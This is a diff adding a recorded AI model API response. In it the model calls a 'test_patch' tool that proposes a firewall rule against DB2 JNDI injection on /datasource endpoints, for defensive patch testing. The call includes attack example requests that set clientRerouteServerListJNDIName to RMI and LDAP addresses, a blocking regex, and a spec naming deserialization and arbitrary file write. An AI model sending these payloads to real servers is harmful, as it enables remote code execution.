@@ -1,0 +1,120 @@
+{
+ "request_sha256": "e488e240826907da4c3ee1d5621e2ba2a2752f8ba64780de6461276af4bf875e",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/datasource/add",
+           "content_type": "application/json",
+           "body": "{\"name\":\"db2_normal\",\"type\":\"db2\",\"host\":\"127.0.0.1\",\"port\":5001,\"dataBase\":\"BLUDB\",\"extraParams\":\"currentSchema=TERMINATOR;description=long-term storage;permission=read;\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/add",
+           "body": "{\"name\":\"mysql_normal\",\"type\":\"mysql\",\"host\":\"127.0.0.1\",\"port\":3306,\"dataBase\":\"test\",\"extraParams\":\"characterEncoding=utf8\"}",
+           "content_type": "application/json"
+          }
+         ],
+         "attack_examples": [
+          {
+           "content_type": "application/json",
+           "method": "POST",
+           "target": "/datasource/add",
+           "body": "{\"name\":\"db2_attack\",\"type\":\"db2\",\"extraParams\":\"CLIENTREROUTESERVERLISTJNDINAME=RMI://127.0.0.1:50388/b73b2d;\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/add",
+           "content_type": "application/json",
+           "body": "{\"name\":\"db2_attack2\",\"type\":\"db2\",\"extraParams\":\"clientRerouteServerListJNDIName=ldap%3a%2f%2f127.0.0.1%3a389%2fexploit\"}"
+          }
+         ],
+         "rules": [
+          {
+           "path": "/datasource",
+           "rationale": "Block DB2 JNDI injection (CVE-2025-57773) by denying RMI/LDAP and clientRerouteServerListJNDIName in datasource requests.",
+           "conditions": [
+            {
+             "value": "(?i)(?:rmi:|rmi://|clientrerouteserverlistjndiname|ldap:|ldaps:)",
+             "target": "ARGS",
+             "operator": "rx",
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            }
+           ],
+           "path_match": "route",
+           "methods": [
+            "POST",
+            "PUT",
+            "GET",
+            "DELETE"
+           ]
+          }
+         ],
+         "spec": {
+          "input_locations": [
+           "json_body",
+           "form_body",
+           "query"
+          ],
+          "capability": "Execute JNDI injection leading to AspectJWeaver deserialization arbitrary file write",
+          "vuln_class": "other",
+          "invariant": "Datasource JDBC URLs and extraParams must not contain RMI or JNDI injection vectors",
+          "methods": [
+           "POST",
+           "PUT",
+           "GET",
+           "DELETE"
+          ],
+          "attacker_inputs": "DB2 datasource configuration extraParams / jdbcUrl containing rmi:// or clientRerouteServerListJNDIName submitted to /datasource endpoints via POST/PUT",
+          "legitimate_traffic": "Normal datasource configuration and management requests without RMI/JNDI parameters",
+          "surface_scope": "several_routes"
+         }
+        },
+        "id": "call_11509296132424269695"
+       },
+       "thoughtSignature": "EvQFCvEFAVjVB3tvlu1a9htT4pRdtO0q5Gtt4eDfcCXVOfSptH+1rquL0HvAYddSKBcsGD/GUhKGeM0W/VKQ3bHq1rCBbm+pQ9adMM46geH1EnxN/824N08zLGUk9WgxjAG7Ra+FzHp5LI9Hd/AQlaM5bc/zCtG7V74D6wBEcRqZjp7/vgK6qFHwOnnFmnjgFjH/2C96+zbWUzXtOWdQOPOVka9A3HetAZgG045MWznW3XJW9ghit9oeXw6asrdBJxlOBc5HvCk/FHx+1ukqaqeQ5iY7tCOXgbTQWwc/xkSKwd8L9NEKJ2AmUdlOZkRchPukXovAWQymXP27HVv8Krw7musjKq/Sx7BK5fVLe20jAfXv0FvXHhMVT4BssMQTheQuc4d6daK88xaFmpbvA0B8WqLQJ3Y+powY/htXRBlynLMLyHncKRV81ndvmBK7jAj386anDZawij6aK0BK9z5udbIhWNt9we/ZBX1xWMEwj1JNW/4fIEcXUJpoFRZT84D1An1PvWjHjEbopLO/jW1dBRsSwxn6sK+D/exZo5HJoY03ws05O+c6o3zEHLllA1XnQmo0rJqKu1/f1jEpray7OxPqcPo8huLNXcaIkykJIBeMNVlvlC+bPCrpWZY8QlqC+x8PLmr8CYwUkec9dmN5eaoLS7qnxu/++eBgKQVeQRpUJ9x2vRm5GAkyW8k9Norw4TBaPdiPWe2cm4gt1KUeGjU3LA8iwAbbuG5cofvqZejz0aRyf5hRNNY/Ae3Lo1w4yJhHlRk0lBsabN6CSnkVzDWVgSYTtSVubpN0H2ab4F51ei2IlKxPI9DqH3Y02ZARTAIF1Q4Snt9YWJhDussKJhuJwJVByn6ny2AM+c0az+4SaMZf2OzMZdoaOtXp4i9D0AZmZaDR+ahPccHpram0ZT4i7Os8Mk6pWLMqh/DdPT7P2sggSXY9U9pXjDgmqrItrQcX+GdY7KKYdQFs+3nSasi06mVqkpIgQ9J8b4biX4jTGded"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 22297,
+   "candidatesTokenCount": 664,
+   "totalTokenCount": 23108,
+   "cachedContentTokenCount": 18450,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 22297
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 18450
+    }
+   ],
+   "thoughtsTokenCount": 147,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "KE4Ua6v0Me-vnsEPsODyuAQ"
+ }
+}
